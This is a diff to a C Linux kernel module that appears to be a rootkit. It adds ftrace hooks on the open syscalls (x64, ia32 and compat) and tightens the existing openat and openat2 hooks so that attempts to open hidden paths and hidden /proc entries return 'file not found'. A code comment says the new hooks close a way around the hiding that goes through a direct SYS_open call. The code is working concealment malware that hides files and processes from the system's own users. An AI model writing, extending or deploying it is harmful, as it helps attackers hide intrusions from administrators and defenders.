@@ -9,6 +9,9 @@
 #define PATH_BUF_SIZE 256
 
 static asmlinkage long (*orig_openat)(const struct pt_regs *);
+static asmlinkage long (*orig_open)(const struct pt_regs *);
+static asmlinkage long (*orig_open32)(const struct pt_regs *);
+static asmlinkage long (*orig_open32_compat)(const struct pt_regs *);
 static asmlinkage long (*orig_openat32)(const struct pt_regs *);
 static asmlinkage long (*orig_readlinkat)(const struct pt_regs *);
 static asmlinkage long (*orig_readlinkat32)(const struct pt_regs *);
@@ -24,6 +27,9 @@ static asmlinkage long (*orig_fstat32)(const struct pt_regs *);
 static notrace asmlinkage long hook_fstat(const struct pt_regs *regs);
 static notrace asmlinkage long hook_fstat32(const struct pt_regs *regs);
 static asmlinkage long (*orig_openat)(const struct pt_regs *);
+static asmlinkage long (*orig_open)(const struct pt_regs *);
+static asmlinkage long (*orig_open32)(const struct pt_regs *);
+static asmlinkage long (*orig_open32_compat)(const struct pt_regs *);
 static asmlinkage long (*orig_execve)(const struct pt_regs *);
 static asmlinkage long (*orig_execveat)(const struct pt_regs *);
 
@@ -89,12 +95,50 @@ out:
 #define O_ACCMODE 3
 #endif
 
+/* Native open(2) (nr 2) has its own wrapper: path in di, flags in si.
+ * Without this hook, syscall(SYS_open, hidden, O_RDONLY) bypasses openat. */
+static notrace asmlinkage long hook_open(const struct pt_regs *regs)
+{
+    const char __user *pathname = (const char __user *)regs->di;
+    int flags = (int)regs->si;
+    if (should_hide_path(pathname) &&
+        (!(flags & O_CREAT) || ((flags & O_ACCMODE) != O_WRONLY)))
+        return -ENOENT;
+    if (is_hidden_proc_path(pathname))
+        return -ENOENT;
+    return orig_open(regs);
+}
+
+static notrace asmlinkage long hook_open32(const struct pt_regs *regs)
+{
+    const char __user *pathname = (const char __user *)regs->bx;
+    int flags = (int)regs->cx;
+    if (should_hide_path(pathname) &&
+        (!(flags & O_CREAT) || ((flags & O_ACCMODE) != O_WRONLY)))
+        return -ENOENT;
+    if (is_hidden_proc_path(pathname))
+        return -ENOENT;
+    return orig_open32(regs);
+}
+
+static notrace asmlinkage long hook_open32_compat(const struct pt_regs *regs)
+{
+    const char __user *pathname = (const char __user *)regs->bx;
+    int flags = (int)regs->cx;
+    if (should_hide_path(pathname) &&
+        (!(flags & O_CREAT) || ((flags & O_ACCMODE) != O_WRONLY)))
+        return -ENOENT;
+    if (is_hidden_proc_path(pathname))
+        return -ENOENT;
+    return orig_open32_compat(regs);
+}
+
 static notrace asmlinkage long hook_openat(const struct pt_regs *regs)
 {
     const char __user *pathname = (const char __user *)regs->si;
     int flags = (int)regs->dx;
     if (should_hide_path(pathname) &&
-        (!(flags & O_CREAT) || ((flags & O_ACCMODE) == O_RDONLY)))
+        (!(flags & O_CREAT) || ((flags & O_ACCMODE) != O_WRONLY)))
         return -ENOENT;
     if (is_hidden_proc_path(pathname))
         return -ENOENT;
@@ -147,7 +191,7 @@ static notrace asmlinkage long hook_openat32(const struct pt_regs *regs)
     const char __user *pathname = (const char __user *)regs->cx;
     int flags = (int)regs->dx;
     if (should_hide_path(pathname) &&
-        (!(flags & O_CREAT) || ((flags & O_ACCMODE) == O_RDONLY)))
+        (!(flags & O_CREAT) || ((flags & O_ACCMODE) != O_WRONLY)))
         return -ENOENT;
     if (is_hidden_proc_path(pathname))
         return -ENOENT;
@@ -160,7 +204,7 @@ static notrace asmlinkage long hook_openat32_compat(const struct pt_regs *regs)
     const char __user *pathname = (const char __user *)regs->cx;
     int flags = (int)regs->dx;
     if (should_hide_path(pathname) &&
-        (!(flags & O_CREAT) || ((flags & O_ACCMODE) == O_RDONLY)))
+        (!(flags & O_CREAT) || ((flags & O_ACCMODE) != O_WRONLY)))
         return -ENOENT;
     if (is_hidden_proc_path(pathname))
         return -ENOENT;
@@ -210,7 +254,7 @@ static asmlinkage long hook_openat2(const struct pt_regs *regs)
     if (how && get_user(flags, (__u64 __user *)how) != 0)
         flags = 0;
     if (should_hide_path(pathname) &&
-        (!(flags & O_CREAT) || ((flags & O_ACCMODE) == O_RDONLY)))
+        (!(flags & O_CREAT) || ((flags & O_ACCMODE) != O_WRONLY)))
         return -ENOENT;
     if (is_hidden_proc_path(pathname))
         return -ENOENT;
@@ -323,6 +367,9 @@ static notrace void hook_acct_process(void)
 
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
+    HOOK("__x64_sys_open",        hook_open,        &orig_open),
+    HOOK("__ia32_sys_open",       hook_open32,      &orig_open32),
+    HOOK("__ia32_compat_sys_open", hook_open32_compat, &orig_open32_compat),
     HOOK("__x64_sys_openat",      hook_openat,      &orig_openat),
     HOOK("__ia32_sys_openat",     hook_openat32,    &orig_openat32),
     HOOK("__ia32_compat_sys_openat", hook_openat32_compat, &orig_openat32_compat),
